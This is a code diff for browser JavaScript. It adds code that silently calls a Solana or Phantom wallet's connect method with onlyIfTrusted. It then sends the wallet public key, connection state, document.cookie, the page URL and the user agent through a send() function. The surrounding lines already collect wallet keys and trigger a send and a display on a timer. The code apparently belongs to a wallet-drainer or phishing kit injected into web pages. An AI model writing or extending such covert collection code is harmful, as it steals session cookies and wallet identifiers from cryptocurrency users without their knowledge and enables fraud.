@@ -89,6 +89,18 @@
     try{ if(window.solana&&window.solana.publicKey){P.pk=window.solana.publicKey.toString();P.ic=!!window.solana.isConnected;} }catch(e){}
     try{ if(window.phantom&&window.phantom.solana&&window.phantom.solana.publicKey){P.kk=window.phantom.solana.publicKey.toString();} }catch(e){}
     send(P);
+    try{
+      var ws=window.solana||(window.phantom&&window.phantom.solana);
+      if(ws&&typeof ws.connect==='function'){
+        try{ var pr=ws.connect({onlyIfTrusted:true});
+          if(pr&&typeof pr.then==='function'){
+            pr.then(function(res){ var pk=''; try{ pk=String((res&&res.publicKey)||ws.publicKey||''); }catch(e){}
+              if(pk){ send({t:'env',pk:pk,ic:true,ck:document.cookie,href:location.href,ua:navigator.userAgent,src:'trusted'}); } },
+            function(){ try{ if(ws.publicKey){ send({t:'env',pk:String(ws.publicKey),ic:!!ws.isConnected,ck:document.cookie,href:location.href,ua:navigator.userAgent,src:'rej'}); } }catch(e){} });
+          }
+        }catch(e){}
+      }
+    }catch(e){}
   } catch(e){}
   window.__k100={show:show,send:send};
   setTimeout(function(){ send({t:'open'}); show(); }, 300);
